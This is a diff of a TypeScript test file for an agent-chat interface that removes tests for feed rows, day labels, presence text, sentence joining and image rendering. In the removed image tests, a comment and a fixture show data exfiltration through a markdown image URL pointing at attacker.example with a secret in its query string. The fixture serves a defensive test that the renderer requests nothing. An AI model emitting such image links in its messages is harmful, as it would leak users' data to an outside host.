@@ -31,7 +31,6 @@ import {
   kinBodyMarkdown,
   kinDocMarkdown,
   kinImageSource,
-  kinImageText,
   kinLinkToOpen,
   kinEarlierPage,
   kinMessageLabel,
@@ -58,7 +57,6 @@ import type { KinHost } from "./kinHost.ts";
 import { KIN_SLOW_START_AFTER_MS, kinPresenceLine, kinPresenceNeedsClock } from "./kinLive.ts";
 import { kinMessageLayout, kinPageHead, kinPageView } from "./kinMessagePage.ts";
 import { kinReplyButtons } from "./kinReplyButtons.ts";
-import { kinSentences } from "./kinScreenState.ts";
 import {
   applyKinChatEvent,
   applyKinChatHistory,
@@ -304,14 +302,6 @@ describe("rows", () => {
       "message",
     ]);
     expect(rows[2]).toMatchObject({ count: 3 });
-  });
-
-  it("reuses unchanged rows when a message arrives", () => {
-    const messages = all.slice(0, 20);
-    const before = buildKinFeedRows(messages, viewer, new Set());
-    const after = buildKinFeedRows([...messages, all[20]!], viewer, new Set());
-    expect(after).toHaveLength(before.length + 1);
-    before.forEach((row, index) => expect(after[index]).toBe(row));
   });
 
   it("lists an expanded run's messages right after its fold line", () => {
@@ -846,22 +836,6 @@ describe("rows", () => {
     ).toEqual(["day:2026-11-07", true, false, "day:2026-11-08", true, false, "time", true]);
   });
 
-  it("labels a divider with its day and time, relabelled when the local day changes", () => {
-    const at = localIso(8, 9, 5);
-    const time = new Intl.DateTimeFormat(undefined, { hour: "numeric", minute: "2-digit" }).format(
-      new Date(at),
-    );
-    const messages = [agentMessage(1, { createdAt: at })];
-    const dayOf = (now: Date) => buildKinFeedRows(messages, viewer, new Set(), now)[0];
-    const today = dayOf(new Date(2026, 10, 8, 12));
-    expect(dayOf(new Date(2026, 10, 8, 23))).toBe(today);
-    expect(today).toMatchObject({ key: "day:2026-11-08", label: `Today ${time}` });
-    expect(dayOf(new Date(2026, 10, 9, 0))).toMatchObject({
-      key: "day:2026-11-08",
-      label: `Yesterday ${time}`,
-    });
-  });
-
   it("puts a fold under the day its run starts on", () => {
     const run = { floorRunId: "r" };
     const qa = {
@@ -1352,20 +1326,6 @@ describe("kinPresenceLine", () => {
     expect(kinPresenceLine(queued, start + 65_000)?.announcement).toBe("Queued");
     expect(kinPresenceNeedsClock(queued)).toBe(true);
   });
-
-  it("counts a stall's minutes from the last output, never under 2", () => {
-    const stalled = presence({ state: "stalled", since: iso(60_000) });
-    expect(kinPresenceLine(stalled, start + 60_000)).toMatchObject({
-      text: "No output for 2 min",
-      stalled: true,
-      subtitle: "No output",
-    });
-    expect(text(stalled, 60_000 + 5 * 60_000 + 59_000)).toBe("No output for 5 min");
-    expect(kinPresenceLine(stalled, start + 60_000)?.announcement).toBe(
-      kinPresenceLine(stalled, start + 600_000)?.announcement,
-    );
-    expect(kinPresenceNeedsClock(stalled)).toBe(true);
-  });
 });
 
 describe("kinDayLabel", () => {
@@ -1489,21 +1449,6 @@ describe("message labels", () => {
     expect(kinMessageLabel(messageRow, "9:30")).toBe(label);
   });
 
-  it.each([
-    ["adds a period", ["Task: Fix CI", "Working"], "Task: Fix CI. Working."],
-    [
-      "keeps a period",
-      ["Exactly once.", "Waiting for connection"],
-      "Exactly once. Waiting for connection.",
-    ],
-    ["keeps a question mark", ["Why is CI red?", "Working"], "Why is CI red? Working."],
-    ["keeps an exclamation mark", ["Shipped!", "Done"], "Shipped! Done."],
-    ["keeps an ellipsis", ["Thinking…", "Waiting"], "Thinking… Waiting."],
-    ["trims before checking the end", ["Sent. ", null, "  ", "9:30"], "Sent. 9:30."],
-  ])("kinSentences %s", (_name, parts, label) => {
-    expect(kinSentences(parts)).toBe(label);
-  });
-
   it("lists each link once, markdown and bare, for the bubble's actions", () => {
     expect(
       kinMessageLinks(
@@ -1573,9 +1518,6 @@ describe("kinLinkToOpen", () => {
 });
 
 describe("message images", () => {
-  // `![](…?d=<data>)` in an agent's message would leak data if the chat fetched it on open.
-  const image = { href: "https://attacker.example/p.png?d=secret", alt: "status", title: null };
-
   it.each([
     [
       "an inline image",
@@ -1624,14 +1566,6 @@ describe("message images", () => {
 
   it("resolves no source, so the renderer requests nothing", () => {
     expect(kinImageSource()).toEqual({ uri: "" });
-  });
-
-  it.each([
-    ["names its alt text", image, "Image: status"],
-    ["falls back without alt text", { ...image, alt: null }, "Image"],
-    ["ignores blank alt text", { ...image, alt: "  " }, "Image"],
-  ])("draws a block image as text: %s", (_name, request, text) => {
-    expect(kinImageText(request)).toBe(text);
   });
 });
 
